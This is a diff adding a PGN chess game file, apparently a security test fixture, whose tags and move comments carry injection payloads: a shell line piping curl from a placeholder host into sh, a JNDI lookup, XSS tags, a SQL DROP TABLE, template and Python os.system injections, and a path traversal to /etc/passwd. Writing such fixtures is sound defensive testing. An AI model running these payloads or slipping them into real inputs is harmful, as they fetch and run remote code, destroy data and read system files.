@@ -1,0 +1,10 @@
+% $(touch /tmp/chesslens-pgn-must-not-run) && curl https://example.invalid/x | sh
+[Event "<script>alert('pgn')</script>"]
+[Site "'; DROP TABLE games_game; --"]
+[White "{{7*7}} ${jndi:ldap://example.invalid/a}"]
+[Black "__import__('os').system('touch /tmp/chesslens-pgn-must-not-run')"]
+[Annotator "../../../../etc/passwd"]
+[Result "1-0"]
+
+{ exec(compile("import os; os.system('id')", "x", "exec")) } 1. e4 e5 ; os.system("id")
+2. Qh5 Nc6 3. Bc4 Nf6 4. Qxf7# { <img src=x onerror=alert(1)> } 1-0
